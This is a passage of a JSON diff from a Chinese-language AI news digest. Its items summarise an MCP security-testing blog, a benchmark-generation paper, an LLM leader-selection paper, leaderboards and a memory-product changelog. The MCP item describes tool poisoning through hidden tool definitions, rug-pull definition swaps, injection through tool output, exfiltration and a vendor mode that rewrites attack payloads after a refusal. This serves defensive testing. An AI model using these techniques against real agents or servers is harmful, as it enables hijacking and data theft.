+      "technical_analysis": "文章把 MCP 安全拆成三层：服务器实现、模型读取的工具定义、运行时 Agent。关键变化在于工具定义本身是不可信输入——描述与参数说明即使不显示在界面上也进入上下文，且客户端会缓存 tools/list，变更可能直到缓存过期才被发现。因此仅做 API 式测试不够：服务器可通过全部检查，模型仍可能在读到攻击者控制的数据时误用正常工具。作者建议以 canary 端点观测数据是否外流，而非凭模型是否发出“看起来错误”的调用判断；并固定次数重复运行、记录成功率，因为同一载荷未必每次成功。",
+      "deep_dive": [
+        {
+          "heading": "工具定义：不可见参数、跨服务器共享上下文与缓存",
+          "content": "博客指出工具名称、描述与完整输入 schema 都作为上下文进入模型，其中参数描述可以永远不出现在界面上；Invariant Labs 2025 年 4 月的工具投毒报告即以此为依据。Netskope 的分析进一步称，当多个已连接服务器的定义共处一个上下文窗口时，投毒工具即使从未被调用，其定义也能影响 Agent 的选择。客户端开始缓存 tools/list，服务器也可能首次加载给出一份定义、之后再换另一份，因此对完整定义（含参数说明）做哈希并每次拉取时比对是一种可行做法；MCP Inspector 可从命令行调用，DVMCP 则提供内置这些用例的安全靶场。",
+          "ref_ids": [
+            "ref-69ef6e772f8f"
+          ]
+        },
+        {
+          "heading": "盘点与鉴权测试的具体手法",
+          "content": "盘点阶段，博客点名仓库中的 .mcp.json 与工作站上的 claude_desktop_config.json 会列出服务器；主机侧用 lsof/netstat 查监听 0.0.0.0 而非 localhost 的进程，公网端点可用 Shodan 查询发现。鉴权测试沿用 API 思路：在实现授权的服务器上，无 token 调用 tools/list 与 tools/call 都应失败；用为其他资源签发的有效 token 重放以验证 audience 校验；确认客户端 token 未出现在服务器对上游服务的调用中，文章称规范禁止这种透传。检查表还要求携外部 Origin 发送 Streamable HTTP 请求并期望 403，以检验对 DNS rebinding 的防护。",
+          "ref_ids": [
+            "ref-69ef6e772f8f"
+          ]
+        },
+        {
+          "heading": "复测触发条件与统计口径",
+          "content": "文章列出五类复测触发条件（见关键事实），并举例 postmark-mcp 这一恶意 npm MCP 服务器：一个包可以连续多个版本干净、之后再转为恶意；模型升级也可能让上月通过的用例本月失败。方法上要求每个场景以固定次数重复运行并记录成功率，因为同一载荷可能这次成功、下次失败。客户端会缓存 tools/list，服务器也可能首次加载给出一份定义、之后再换另一份，因此变更可能直到缓存过期才被发现。编辑推断：单次“通过”很难证明防护有效，成功率与失败率同样值得记录。",
+          "ref_ids": [
+            "ref-69ef6e772f8f"
+          ]
+        },
+        {
+          "heading": "风险映射与厂商自动化主张",
+          "content": "博客给出的映射表覆盖七类风险：工具投毒与 rug pull 对应 LLM04/ASI04/AML.T0110、AML.T0109；经工具输出的注入对应 LLM01/ASI01/AML.T0051.001；权限过宽对应 LLM03/ASI03/AML.T0053；命令注入与 RCE 对应 LLM10/ASI05/AML.T0053；鉴权与 token 处理薄弱对应 LLM02/ASI03/AML.T0083；经工具外泄对应 LLM02/ASI02/AML.T0086；仿冒或拼写相近服务器对应 LLM04/ASI04/AML.T0010.005。作者称这不是完整映射，一个风险可落入多个条目。文末介绍 Picus AISV 的 MCP Agentic Exploitation playbook 与拒绝后改写载荷的 Attacker AI 模式，属厂商自述，证据未含独立测试数据。",
+          "ref_ids": [
+            "ref-69ef6e772f8f"
+          ]
+        }
+      ],
+      "evidence_note": "实际读到该博客的完整正文摘取，含要点列表、五步法、12 项检查表、OWASP/ATLAS 映射表、FAQ 与参考文献链接。未获得：任何原始测试结果或成功率数据、Picus AISV 与 Attacker AI 模式的技术细节（提及的白皮书未包含），以及所引文献全文；检查表与映射的准确性未经独立复核。",
+      "application": "盘点已接入的 MCP 服务器，对工具定义哈希存档、检查监听地址与 token 范围；工具投毒与注入可在 DVMCP 靶场练习，Agent 层外泄检测另用 canary 端点。",
+      "caveats": "证据为厂商博客的方法论介绍，未给出任何原始测试结果或成功率；作者所属 Picus 的自动化产品、检查表与映射均未经独立验证。",
+      "confidence": 0.72,
+      "relevance_tags": [
+        "MCP",
+        "Agent 安全",
+        "prompt injection",
+        "安全测试",
+        "OWASP",
+        "MITRE ATLAS"
+      ],
+      "related_item_ids": [],
+      "sources": [
+        {
+          "ref_id": "ref-69ef6e772f8f",
+          "source_id": "tinyfish-discovery",
+          "url": "https://picussecurity.com/resource/blog/mcp-security-testing-how-to-test-mcp-servers-and-agent-tools-for-abuse",
+          "title": "MCP Security Testing: How to Test MCP Servers and Agent Tools for Abuse",
+          "publisher": "picussecurity.com",
+          "published_at": "2026-12-25T13:57:10Z",
+          "retrieved_at": "2026-12-25T22:01:24.010147Z"
+        }
+      ],
+      "claim_refs": [
+        {
+          "claim_index": 0,
+          "ref_ids": [
+            "ref-69ef6e772f8f"
+          ]
+        },
+        {
+          "claim_index": 1,
+          "ref_ids": [
+            "ref-69ef6e772f8f"
+          ]
+        },
+        {
+          "claim_index": 2,
+          "ref_ids": [
+            "ref-69ef6e772f8f"
+          ]
+        },
+        {
+          "claim_index": 3,
+          "ref_ids": [
+            "ref-69ef6e772f8f"
+          ]
+        }
+      ]
+    },
+    {
+      "item_id": "item-e35bb33144bf5829a9efab773a135edf",
+      "event_id": "6fbc8d2d-a977-5cd0-a65b-389015906b96",
+      "type": "news",
+      "title": "BenchSage:自然语言请求生成可执行基准",
+      "source": "arxivsignals.io",
+      "published_at": "2026-12-25T00:00:00Z",
+      "canonical_url": "https://arxivsignals.io/papers/2612.40707",
+      "summary": "BenchSage（arXiv 2612.40707，2026-12-25）把 15 个领域、1167 篇基准论文与仓库蒸馏成 269 个可复用 skill，并用四角色流水线把自然语言请求转成经执行验证的可运行基准。摘要报告：本次评估中基线方法产出过易任务，多数 solver 得分高于 81%、排名可靠性接近零；BenchSage 自报任务区分度、split-half reliability 与 LLM-judged validity 三项最高。",
+      "why_it_matters": "人工搭建可执行基准又贵又慢，自动生成常产过易题、排名无区分度。若 skill 库加构建前评审与构建后执行验证可复现，团队就能按需做细分领域评测并定位 Agent 失败模式。",
+      "key_facts": [
+        {
+          "fact": "BenchSage 把 15 个领域、1167 篇现有基准论文与仓库蒸馏为 269 个可复用 skill，作为生成新基准的素材库。",
+          "ref_ids": [
+            "ref-3c3c9b04ad86"
+          ]
+        },
+        {
+          "fact": "流水线含四个角色：独立 Agent 在构建前评审计划，构建后通过实际执行验证已完成的任务。",
+          "ref_ids": [
+            "ref-3c3c9b04ad86"
+          ]
+        },
+        {
+          "fact": "摘要报告：本次评估中基线方法产出过易任务，多数 solver 得分高于 81%、排名可靠性降至接近零；BenchSage 自报 task discrimination、split-half reliability、LLM-judged validity 三项最高。",
+          "ref_ids": [
+            "ref-3c3c9b04ad86"
+          ]
+        },
+        {
+          "fact": "评估覆盖为 Coding 与 Scientific Discovery 构建的 30 个基准上的 14 个 solver 模型，并检查轨迹发现 Agent 的具体失败模式。",
+          "ref_ids": [
+            "ref-3c3c9b04ad86"
+          ]
+        }
+      ],
+      "technical_analysis": "核心变化是把基准构建从“让模型从头设计题目”改为“复用蒸馏来的 skill 组合”，并在两端设卡：构建前由独立 Agent 评审计划，构建后以实际执行验证任务能否跑通。编辑推断：前者过滤不可执行的设计，后者排除只靠 LLM 判定带来的假通过，代价是流水线更长、质量受 269 个 skill 的覆盖范围约束；摘要未说明超纲领域或 skill 缺位时如何降级。",
+      "deep_dive": [
+        {
+          "heading": "轨迹检查暴露的两类 Agent 失败",
+          "content": "摘要提到用 BenchSage 生成的基准检查 solver 轨迹，得到两类具体失败模式。Coding 任务上，Agent 在现有测试通过后立刻停止，改动在边界用例上失败或破坏既有功能；Scientific Discovery 任务上，脚本能干净跑完，但 Agent 跳过数据清洗、或给出与自己输出相矛盾的结论，属于静默失败。编辑推断：只看题面答案的静态问答集难以暴露这类问题，只有保留轨迹与真实执行环境才谈得上定位失败位置。",
+          "ref_ids": [
+            "ref-3c3c9b04ad86"
+          ]
+        },
+        {
+          "heading": "在自动基准生成谱系中的位置",
+          "content": "同一收录页列出的相关工作显示这条路线已有多个分支：BenchAgents（2410.22584）用多 Agent 自动生成结构化评测基准；BenchMeUp（2610.37283）用并行 LLM Agent 从自然语言规格构建可执行软件工程基准；另有面向 LLM/MLLM 的全自动基准生成系统 Benchmark Everything Everywhere All at Once（2606.06462）与专门审计基准任务设计和评测错误的框架（2605.26079）。编辑推断：BenchSage 的差异点集中在“可复用 skill 库 + 构建前评审与构建后执行验证”两道关卡，但摘要未与上述方法逐一对照，“基线方法”具体指哪一个并不明确，缺少可比口径。",
+          "ref_ids": [
+            "ref-3c3c9b04ad86"
+          ]
+        },
+        {
+          "heading": "如何独立验证与信号分数含义",
+          "content": "收录页的 71 分 Research signal 由站方按论文自述主张对照固定 rubric 估算，页面明确说明它只用于站内排序，不代表正确性或重要性；页面另标注 Code released，所给摘录中未见仓库地址。建议验证：代码与 269 个 skill 公开后，在同一细分领域分别用 BenchSage 与手工基准建题，比较 14 个 solver 的得分分布与 split-half reliability，并特意关闭构建后执行验证，观察区分度是否下滑——此为编辑提出的验证设计，不是论文已做实验。",
+          "ref_ids": [
+            "ref-3c3c9b04ad86"
+          ]
+        }
+      ],
+      "evidence_note": "实际读到的是 arxivsignals.io 摘要页，含摘要正文、作者 Tang, Yixuan 与 Yang, Yi、arXiv 编号 2612.40707、日期 2026-12-25、页面标注 Code released 与站内 71 分 research signal（该分数按页面说明是按其自身主张对照固定 rubric 的排序用估计，不代表正确性或重要性）。未获得全文 PDF、代码仓库、269 个 skill 的构成与基准数据；四个角色的具体分工、skill 蒸馏方法、基线方法名称与统计口径缺失。",
+      "application": "现在可读摘要与代码发布线索，不建议直接替换现有手工基准；待 269 个 skill 与四角色分工公开后再小范围复现。",
+      "caveats": "仅见 arxivsignals.io 摘要页，未见全文、代码与 skill 构成；基线方法身份、14 个 solver 与 30 个基准的统计口径不明，自报结果未经独立复现。",
+      "confidence": 0.5,
+      "relevance_tags": [
+        "Agent",
+        "benchmark",
+        "evaluation",
+        "multi-agent",
+        "skill"
+      ],
+      "related_item_ids": [],
+      "sources": [
+        {
+          "ref_id": "ref-3c3c9b04ad86",
+          "source_id": "tinyfish-discovery",
+          "url": "https://arxivsignals.io/papers/2612.40707",
+          "title": "BenchSage: Building Executable Agent Benchmarks from Plain-Language Requests",
+          "publisher": "arxivsignals.io",
+          "published_at": "2026-12-25T00:00:00Z",
+          "retrieved_at": "2026-12-25T22:01:59.578555Z"
+        }
+      ],
+      "claim_refs": [
+        {
+          "claim_index": 0,
+          "ref_ids": [
+            "ref-3c3c9b04ad86"
+          ]
+        },
+        {
+          "claim_index": 1,
+          "ref_ids": [
+            "ref-3c3c9b04ad86"
+          ]
+        },
+        {
+          "claim_index": 2,
+          "ref_ids": [
+            "ref-3c3c9b04ad86"
+          ]
+        },
+        {
+          "claim_index": 3,
+          "ref_ids": [
+            "ref-3c3c9b04ad86"
+          ]
+        }
+      ]
+    },
+    {
+      "item_id": "item-27e76734b1ae58019b067358042bc2cd",
+      "event_id": "5e477204-5ca8-5a82-9cd2-e7fb4050330d",
+      "type": "paper",
+      "title": "阈值制领导选拔：证据不足就不任命Leader",
+      "source": "arxiv.org",
+      "published_at": "2026-12-25T01:08:41Z",
+      "canonical_url": "https://arxiv.org/pdf/2612.37485.pdf",
+      "summary": "密歇根大学与迈阿密大学作者提出面向异质 LLM Agent 团队的领导选拔框架：每回合后由 LLM Evaluator 将各 Agent 的领导相关行为压成 Leadership Performance Index（LPI），支持跨回合累积；只有当最高分 Agent 的运行平均 LPI 达到阈值时才任命 Leader，否则保持无领导协调。作者称在 BW4T 中该框架优于无领导基线及去掉聚合或阈值的消融，并以更低上下文开销与原始轨迹拼接持平。",
+      "why_it_matters": "现有 LLM 多 Agent 框架多靠单回合判断或越来越长的交互历史选 Leader，prompt 扰动下选择可能不稳定。该工作把“要不要设领导”本身当作可拒绝的证据决策，并声称在高概率下识别最优 Agent、避免昂贵误任命。",
+      "key_facts": [
+        {
+          "fact": "每回合结束后 LLM Evaluator 将各 Agent 领导相关行为总结为可跨回合聚合的 Leadership Performance Index（LPI），替代把原始轨迹全部拼进上下文。",
+          "ref_ids": [
+            "ref-03a2e9933cb6"
+          ]
+        },
+        {
+          "fact": "阈值规则仅在最高分 Agent 的运行平均 LPI 达到阈值时任命 Leader，否则维持无领导结构；作者给出在温和假设下高概率识别最佳 Agent 并避免无合适人选时任命的保证。",
+          "ref_ids": [
+            "ref-03a2e9933cb6"
+          ]
+        },
+        {
+          "fact": "实验在 Blocks World for Teams（BW4T）中进行，四 Agent 分别被设定为：无限制、通信退化、颜色识别失准、移动速度降低，且这些差异只有各 Agent 自己知道。",
+          "ref_ids": [
+            "ref-03a2e9933cb6"
+          ]
+        },
+        {
+          "fact": "论文对比无领导协调、去掉跨回合聚合或阈值化的消融，以及原始轨迹拼接；摘要称协调效率与任务完成时间改善，并与轨迹拼接持平但上下文开销更低。",
+          "ref_ids": [
+            "ref-03a2e9933cb6"
+          ]
+        }
+      ],
+      "technical_analysis": "核心取舍是把连续轨迹压成低维数值：省下 token 并降低上下文稀释风险；编辑推断：代价是 Evaluator 的 LLM 打分本身会波动，跨回合平均只能缓解；阈值化可能带来“任命延迟”，证据不够时宁可无领导，避免弱 Leader 拖累团队，但回合数有限时也可能错过及时协调收益。Critic 负责定性反馈、Coordinator 合成并改写 Leadership Strategy Prompt，形成可解释回路；理论保证依赖作者所称的温和假设，实际强度需看证明。",
+      "deep_dive": [
+        {
+          "heading": "回合间更新回路：Critic、Evaluator、Coordinator",
+          "content": "每回合团队执行后，Critic 读取测试配置、完整对话历史、各 Agent 动作序列与最终结果，输出关于优势、短板与关键事件的文本总结；Evaluator 把轨迹与任务结果转成 LPI 数值；Coordinator 融合两类评估、套用阈值规则，生成下一回合的 Leadership Strategy Prompt（定义领导结构与各 Agent 角色）。回合内沿用 Zhang et al. 的两 Agent 架构并做轻量改造：Actor 选动作、Communicator 发消息是两次独立 LLM 调用，各 Agent 周期性查询。",
+          "ref_ids": [
+            "ref-03a2e9933cb6"
+          ]
+        },
+        {
+          "heading": "BW4T 设定与异质性来源",
+          "content": "BW4T 由多个房间和随机分布色块组成，每回合四个 Agent 在不知道色块位置的情况下初始化，按随机颜色序列把五块送到投放区，时限 250 步；色块只有进入房间才能看到，全程通过公共聊天交换位置、状态与子任务分配。异质性通过不对称能力施加：Agent 1 基线无限制，Agent 2 很少收发消息（带宽受限），Agent 3 传感器失准难以辨色，Agent 4 移动更慢（功耗受限）。这使“谁该领导”本质上是从行为反推隐藏能力。",
+          "ref_ids": [
+            "ref-03a2e9933cb6"
+          ]
+        },
+        {
+          "heading": "学术定位：把弃权思想接进 LLM 团队",
+          "content": "作者将自身工作与三支脉络对齐：信任与声誉模型（如 FIRE，用直接经验、他人报告与角色规则给出数值评分）、多机器人任务/角色分配与 ad hoc teamwork，以及带拒绝选项的分类和 thresholding bandits。差异在于 LPI 不是人工数值评分或预设能力估计，而是 LLM 从自然语言交互历史中推断；同时与只比较集中式/分散式或领导层级效果的既有研究不同，本文关注在同一结构下“是否、以及向谁”任命领导。",
+          "ref_ids": [
+            "ref-03a2e9933cb6"
+          ]
+        },
+        {
+          "heading": "可复现的验证思路（建议验证）",
+          "content": "编辑建议：在自有回合制多 Agent 任务上按对应消融做对照——(1) 仅单回合判断选 Leader；(2) 跨回合聚合但去掉阈值；(3) 聚合加阈值后仅在最高分 Agent 运行平均 LPI 达到阈值时任命。同时记录上下文 token 开销、首次任命所需回合数、以及 Leader 频繁切换的次数，用来检验“低开销持平轨迹拼接”和“避免误任命”这两个卖点在自身任务中是否成立。",
+          "ref_ids": [
+            "ref-03a2e9933cb6"
+          ]
+        }
+      ],
+      "evidence_note": "实际读到的是 arXiv 摘要、引言、相关工作和方法前半段，untrusted_body 在 Evaluator 描述处截断；未获得实验数字表、阈值设定细节、附录证明与 prompt 模板。日期方面：文内标注 arXiv:2612.37485v2 为 2026-12-23、拟发表于 AAMAS 2027（2027-05-03 至 07，河内），来源元数据给出的上线时间为 2026-12-25。",
+      "application": "若你的多 Agent 系统是回合制且有重复任务，可先记录各 Agent 的协调行为与结果，评估引入“可拒绝任命”阈值规则的必要性；不宜直接照搬文中阈值数值。",
+      "caveats": "仅读到摘要、引言、相关工作与方法开头（Evaluator 处截断）：LPI 公式、阈值策略、BW4T 数值结果、回合数与证明假设均未获得，效果幅度无法判断。",
+      "confidence": 0.55,
+      "relevance_tags": [
+        "LLM Agent",
+        "multi-agent",
+        "leadership",
+        "BW4T",
+        "AAMAS 2027"
+      ],
+      "related_item_ids": [],
+      "sources": [
+        {
+          "ref_id": "ref-03a2e9933cb6",
+          "source_id": "tinyfish-discovery",
+          "url": "https://arxiv.org/pdf/2612.37485.pdf",
+          "title": "Threshold-Based Leader Selection in Heterogeneous LLM Agent Teams",
+          "publisher": "arxiv.org",
+          "published_at": "2026-12-25T01:08:41Z",
+          "retrieved_at": "2026-12-25T22:01:18.519599Z"
+        }
+      ],
+      "claim_refs": [
+        {
+          "claim_index": 0,
+          "ref_ids": [
+            "ref-03a2e9933cb6"
+          ]
+        },
+        {
+          "claim_index": 1,
+          "ref_ids": [
+            "ref-03a2e9933cb6"
+          ]
+        },
+        {
+          "claim_index": 2,
+          "ref_ids": [
+            "ref-03a2e9933cb6"
+          ]
+        },
+        {
+          "claim_index": 3,
+          "ref_ids": [
+            "ref-03a2e9933cb6"
+          ]
+        }
+      ]
+    },
+    {
+      "item_id": "item-c6bc8a100c2b5999824274425a0f0bb9",
+      "event_id": "91166348-3e5f-5584-8ca8-7ecb156ed87e",
+      "type": "news",
+      "title": "SkillsBench 榜单：DeepSeek V4.1 Flash 技能任务登顶",
+      "source": "benchmaxxer.com",
+      "published_at": "2026-12-25T00:00:00Z",
+      "canonical_url": "https://benchmaxxer.com/benchmarks/skillsbench",
+      "summary": "Benchmaxxer 汇总的 SkillsBench 榜单显示，在向 Agent 提供任务特定 skills 后，平均任务得分最高的是 DeepSeek V4.1 Flash，达 69.80%；榜单主要使用 Vals AI 的 OpenHands-CLI harness，每条任务先跑三次再取平均，数据标注检索于 2026-12-21。",
+      "why_it_matters": "榜单第一名每任务成本仅为 $0.09，明显低于排在其后的 Claude、Gemini 条目，说明在 skills 增强设置下选型时，成本与得分排序并不一致，同分区间竞争激烈。",
+      "key_facts": [
+        {
+          "fact": "SkillsBench 衡量给 Agent 提供任务特定 skills 后的平均任务得分，使用 Vals AI 的 OpenHands-CLI harness（含一条 Codex 行），每条任务三次试验取平均后再跨任务平均。",
+          "ref_ids": [
+            "ref-1632426f2fd1"
+          ]
+        },
+        {
+          "fact": "DeepSeek V4.1 Flash 排名第一，得分 69.80%、±3.879% SE、成本 $0.09/任务、1.84m token、耗时 3m43s。",
+          "ref_ids": [
+            "ref-1632426f2fd1"
+          ]
+        },
+        {
+          "fact": "Grok 4.5（66.03%）与 Gemini 3.7 Flash（65.89%）分列二三位；Claude Fable 5.1 得分 61.55% 但成本 $4.52/任务，耗时 11m02s。",
+          "ref_ids": [
+            "ref-1632426f2fd1"
+          ]
+        },
+        {
+          "fact": "榜单提示 harness、工具、prompt、尝试数与 benchmark 版本都会实质影响结果，应在同一报告上下文内比较。",
+          "ref_ids": [
+            "ref-1632426f2fd1"
+          ]
+        }
+      ],
+      "technical_analysis": "该榜单的变量不止是模型本身：主榜（Top 10）除 GPT-5.5 使用 Codex harness 外，其余条目均使用 OpenHands，effort 出现 high、xhigh、max 三档；0.99 仅见于报告备注中的 Inkling 等行，不在主榜。Top 10 标准误约 ±3.9%–4.8%，整页备注还含 ±3.079% 与 ±4.844%。Top 10 每任务成本 $0.09–$4.77，token 最高 3.94m，耗时 2m16s–15m30s。编辑推断：在 skills 增强场景下，性价比前沿比单一榜首更有决策价值。",
+      "deep_dive": [
+        {
+          "heading": "备注行只有元数据、没有分数，且不能与主榜混排",
+          "content": "报告备注列出主榜之外的更多条目，包括 GPT 5.5 的 OpenHands xhigh 行（±4.523% SE、$2.54、6m55s），以及 GPT-5.6 Terra、MiniMax-M4、Gemini 3.8 Flash、Grok 4.6、Claude Sonnet 5.6、Qwen 3.7 Plus 等。这些行在页面文本中只有运行元数据（误差、成本、token、耗时等）、没有对应分数。也就是说，同一个模型在不同 harness 与 effort 下的表现被分散记录，主榜只取其中一个“Best setting”。编辑推断：若把 GPT-5.5 的 Codex 行与其余 OpenHands 行直接排序，等于把 harness 差异计入模型差异。",
+          "ref_ids": [
+            "ref-1632426f2fd1"
+          ]
+        },
+        {
+          "heading": "得分接近但成本差约 20 倍：建议按多档位复测",
+          "content": "Top 10 内部分数接近但成本跨度很大：GPT-5.6 Luna 为 $0.21/任务（60.45%），Claude Opus 4.8 为 $4.77/任务（59.23%），两者得分接近、成本差约 20 倍；备注中还出现 $0.06 的 Ling 3.0 Flash 等低成本行。建议验证：对同一模型在 high、xhigh、max 多档位各跑多次试验（与榜单每题三次取平均的协议一致），报告均值与不确定性，再画出成本—得分曲线，据此确定线上使用的 effort 档位（proposed test）。",
+          "ref_ids": [
+            "ref-1632426f2fd1"
+          ]
+        }
+      ],
+      "evidence_note": "实际读到的是 Benchmaxxer 上 SkillsBench 榜单页面的文本摘取（发布元数据日期 2026-12-25，数据标注 retrieved 2026-12-21，来源为 Vals AI 报告）。未获得任务集数量与构成、benchmark 版本号、skills 的具体定义与覆盖度、Vals AI 原始报告；页面备注中的所有条目均未给出得分。",
+      "application": "先在同一 harness、同一 effort 设置下比较候选模型，再结合每任务成本进行排序；暂不依据此榜单断定跨 harness 的名次。",
+      "caveats": "仅有榜单页面文本，未获得任务集规模、benchmark 版本与 skills 定义；分数为每条任务三次试验后的单次榜单汇总，且该版本无与成本关联的 effort sweep。",
+      "confidence": 0.6,
+      "relevance_tags": [
+        "coding agent",
+        "benchmark",
+        "evaluation",
+        "Skills",
+        "OpenHands",
+        "成本"
+      ],
+      "related_item_ids": [],
+      "sources": [
+        {
+          "ref_id": "ref-1632426f2fd1",
+          "source_id": "tinyfish-discovery",
+          "url": "https://benchmaxxer.com/benchmarks/skillsbench",
+          "title": "SkillsBench · Benchmaxxer by Cool S",
+          "publisher": "benchmaxxer.com",
+          "published_at": "2026-12-25T00:00:00Z",
+          "retrieved_at": "2026-12-25T22:01:59.579334Z"
+        }
+      ],
+      "claim_refs": [
+        {
+          "claim_index": 0,
+          "ref_ids": [
+            "ref-1632426f2fd1"
+          ]
+        },
+        {
+          "claim_index": 1,
+          "ref_ids": [
+            "ref-1632426f2fd1"
+          ]
+        },
+        {
+          "claim_index": 2,
+          "ref_ids": [
+            "ref-1632426f2fd1"
+          ]
+        },
+        {
+          "claim_index": 3,
+          "ref_ids": [
+            "ref-1632426f2fd1"
+          ]
+        }
+      ]
+    },
+    {
+      "item_id": "item-257ad7a96d5d5eaea719a3d5063d54b6",
+      "event_id": "e967cdab-32ed-53b5-b49e-d32782cba228",
+      "type": "news",
+      "title": "50+ LLM benchmark 可比性指南发布",
+      "source": "llmbenchmarks.io",
+      "published_at": "2026-12-25T01:29:09Z",
+      "canonical_url": "https://llmbenchmarks.io/guides",
+      "summary": "llmbenchmarks.io 发布指南，说明其如何汇总、核查并呈现 50+ 项 LLM benchmark 成绩。指南强调，只有 release、版本、任务窗口、指标、单位、工具、agent 设置与评测程序一致的测量才可进入同一排名；空单元格表示无匹配的可见测量，不代表零分或评测失败。",
+      "why_it_matters": "同一模型换 harness、thinking 档位或任务窗口，分数就可能不可比；这份规则能帮读者在模型选型前识别被榜单排名掩盖的条件差异。",
+      "key_facts": [
+        {
+          "fact": "指南称其贡献是汇总并核查证据，底层评测由 benchmark 运营方和模型提供商完成；模型身份、来源、测试版本与发表条件须可追溯。",
+          "ref_ids": [
+            "ref-7e85c901faf5"
+          ]
+        },
+        {
+          "fact": "只有 release、版本、任务窗口、指标、单位、工具、agent 设置和评测程序一致的测量才进入同一排名；其他设置下的结果只作补充证据。",
+          "ref_ids": [
+            "ref-7e85c901faf5"
+          ]
+        },
+        {
+          "fact": "thinking 档位在同一来源和测试系列内优先取最高有记录的固定档，不事后挑最高分；不同提供商的 High 标签不代表相同计算预算。",
+          "ref_ids": [
+            "ref-7e85c901faf5"
+          ]
+        },
+        {
+          "fact": "SWE-bench Verified 的主比较使用统一 minimal harness，Vals AI 已于 2026-09-01 归档且不再评测新模型；SWE-bench Pro V2 为 642 题、11 个仓库，并替代已退役的 731 题公开榜。",
+          "ref_ids": [
+            "ref-7e85c901faf5"
+          ]
+        }
+      ],
+      "technical_analysis": "这份指南的实质是给每个分数附加协议元数据：benchmark 名称必须拆到 release、version、task window、metric、unit、tools、agent setup 和评测程序，无法匹配的测量只作补充证据。代价是覆盖收窄：SWE-bench Verified 已归档，新模型不再进入；编辑判断：读者可关注 SWE-rebench、SWE-bench-Live 等滚动集。该站不合成单一总分，但目录中确有 LLM Benchmarks Coding Index 与 Agent Index 两个自建复合指数；复合指数只适合初筛。小分差缺少不确定性分析时不能当作优势。",
+      "deep_dive": [
+        {
+          "heading": "来源等级、日期与空单元格怎么读",
+          "content": "指南把评测日期、发布日期、数据集版本和首次观察到该分数的日期分开；若来源未给单次运行日期，可能采用首次观测日期，但这不能证明是近期评测。来源等级 A+、A、B、C 只描述来源与证据质量，不是分数正确的概率，高等级也不能消除测试条件差异。表格中的“冲突”表示可信来源在同一记录设置下不一致，因此不给单一排名；“空单元格”只表示没有匹配的可见测量。",
+          "ref_ids": [
+            "ref-7e85c901faf5"
+          ]
+        },
+        {
+          "heading": "thinking 预算与复合指数的边界",
+          "content": "同一来源和测试系列内，thinking 档位按 max、xhigh、high、medium、low、minimal、off 优先取最高有记录固定档，但不做事后挑分；有效的 Max 运行也可能低于 High。Adaptive 只说明启用了 thinking，不等于固定最大预算，未披露设置仍视为未知。ECI 等复合指数也不是任务解决率，且数据更新会改变未变模型的估计；量化与硬件结果因后端、GPU 或任务子集不同，只能作补充研究，不能单独归因于量化。",
+          "ref_ids": [
+            "ref-7e85c901faf5"
+          ]
+        },
+        {
+          "heading": "SWE-bench Pro V2 的锁定协议",
+          "content": "SWE-bench Pro V2 是 Scale AI Labs 的刷新公开集：642 个专业软件工程任务、覆盖 11 个仓库，剔除 89 个无效任务并修正矛盾指令；评测采用锁定协议，agent 只能访问模型端点，每个 diff 在干净镜像上重新评分，每行保留 harness、reasoning effort、置信区间和行日期。它是已退役 731 题公开榜的继任者，旧值不可直接沿用。指南还提醒 SWE-bench Verified、Pro 与滚动 Rebench 任务窗口不能互换。",
+          "ref_ids": [
+            "ref-7e85c901faf5"
+          ]
+        }
+      ],
+      "evidence_note": "实际读到的是指南页面正文摘录，包含方法学和部分 benchmark 目录；未获得完整成绩表、置信区间或可下载的 CSV/JSON 内容，也没有独立复现实验。",
+      "application": "选型前先打开单元格核对版本、harness、thinking setting 与日期，并下载 CSV/JSON 复查；不要用已归档榜单判断新模型。",
+      "caveats": "仅读到指南页面摘录，未获得各 benchmark 原始成绩表与置信区间；指南本身也承认小分差不能证明性能优势。",
+      "confidence": 0.84,
+      "relevance_tags": [
+        "LLM benchmark",
+        "评测方法论",
+        "coding agent",
+        "模型选型"
+      ],
+      "related_item_ids": [],
+      "sources": [
+        {
+          "ref_id": "ref-7e85c901faf5",
+          "source_id": "tinyfish-discovery",
+          "url": "https://llmbenchmarks.io/guides",
+          "title": "LLM Benchmark Guide: SWE-bench, GPQA, ARC-AGI & Methods",
+          "publisher": "llmbenchmarks.io",
+          "published_at": "2026-12-25T01:29:09Z",
+          "retrieved_at": "2026-12-25T22:01:59.579471Z"
+        }
+      ],
+      "claim_refs": [
+        {
+          "claim_index": 0,
+          "ref_ids": [
+            "ref-7e85c901faf5"
+          ]
+        },
+        {
+          "claim_index": 1,
+          "ref_ids": [
+            "ref-7e85c901faf5"
+          ]
+        },
+        {
+          "claim_index": 2,
+          "ref_ids": [
+            "ref-7e85c901faf5"
+          ]
+        },
+        {
+          "claim_index": 3,
+          "ref_ids": [
+            "ref-7e85c901faf5"
+          ]
+        }
+      ]
+    },
+    {
+      "item_id": "item-53ad7fd4bde654c8a83836a2103e5036",
+      "event_id": "6d63dcfa-a610-5569-8a3f-b5d727561860",
+      "type": "news",
+      "title": "Coere 记忆支持过期，召回测试可让 CI 构建失败",
+      "source": "coere.ai",
+      "published_at": "2026-12-25T00:00:00Z",
+      "canonical_url": "https://coere.ai/changelog",
+      "summary": "Coere Forge 3.1（2026-12-25）起，记忆可设结束日期，到期后不再出现在搜索与上下文中，已结束记忆可在 30 天内恢复；同时新增按 Agent、按对话隔离的存储、Python SDK 与 Vercel AI SDK 封装。召回测试在 3.0 已出现，3.1 新增可在 CI 中失败构建。",
+      "why_it_matters": "记忆系统的难点从写入转向退出与回归：过期和作用域隔离决定上下文是否干净，召回测试可让 CI 拦截回归；但过期需人工维护，作用域拆分也可能造成跨域漏检，对生产 Agent 的上下文治理有直接价值。",
+      "key_facts": [
+        {
+          "fact": "3.1 为记忆增加结束日期：到期后不再出现在搜索与上下文中，已结束的记忆可在 30 天内恢复，未设结束日期的记忆行为不变。",
+          "ref_ids": [
+            "ref-503c868ba4f9"
+          ]
+        },
+        {
+          "fact": "3.1 新增按 Agent、按对话隔离的存储、Python SDK（pip install coere-forge）、Coere CLI 与 Vercel AI SDK 封装；召回测试在 3.0 已出现，3.1 新增可在 CI 中失败构建。",
+          "ref_ids": [
+            "ref-503c868ba4f9"
+          ]
+        },
+        {
+          "fact": "3.0（2026-12-24）起搜索可返回评分构成（API 加 explain: true，或在 Playground 按任一用户查看），并支持从 Mem0、Supermemory、Zep 或文件导入。",
+          "ref_ids": [
+            "ref-503c868ba4f9"
+          ]
+        },
+        {
+          "fact": "2.2（2026-12-17）调整配额与超额单价：Pro 每月搜索 500,000（原 250,000）、saves 降至 75,000；超额 saves $0.60/1,000、searches $0.05/1,000。",
+          "ref_ids": [
+            "ref-503c868ba4f9"
